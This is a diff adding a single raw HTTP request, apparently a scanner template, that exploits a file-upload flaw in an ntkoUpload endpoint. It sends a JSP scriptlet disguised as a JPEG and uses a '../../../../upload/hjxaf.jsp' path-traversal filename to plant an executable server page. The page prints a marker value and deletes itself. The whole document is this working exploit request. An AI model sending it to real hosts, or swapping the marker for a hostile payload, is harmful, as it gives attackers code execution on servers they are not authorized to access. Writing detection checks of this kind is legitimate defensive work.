@@ -1,0 +1,22 @@
+POST /jc6/ntkoUpload/ntko-upload!upload.action HTTP/1.1
+Host: {{Hostname}}
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 600
+Content-Type: multipart/form-data; boundary=195f850f295ca76329b90df79ba181a7bffe4d5f06996ad0075dc8b45955
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/56.0.1334.101 Safari/537.36
+
+--195f850f295ca76329b90df79ba181a7bffe4d5f06996ad0075dc8b45955
+Content-Disposition: form-data; name="upLoadFile"; filename="hjxaf.jpg"
+Content-Type: image/jpeg
+
+<% out.print(111*222);new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+--195f850f295ca76329b90df79ba181a7bffe4d5f06996ad0075dc8b45955
+Content-Disposition: form-data; name="Submit"
+
+upload
+--195f850f295ca76329b90df79ba181a7bffe4d5f06996ad0075dc8b45955
+Content-Disposition: form-data; name="filename"
+
+../../../../upload/hjxaf.jsp
+--195f850f295ca76329b90df79ba181a7bffe4d5f06996ad0075dc8b45955--
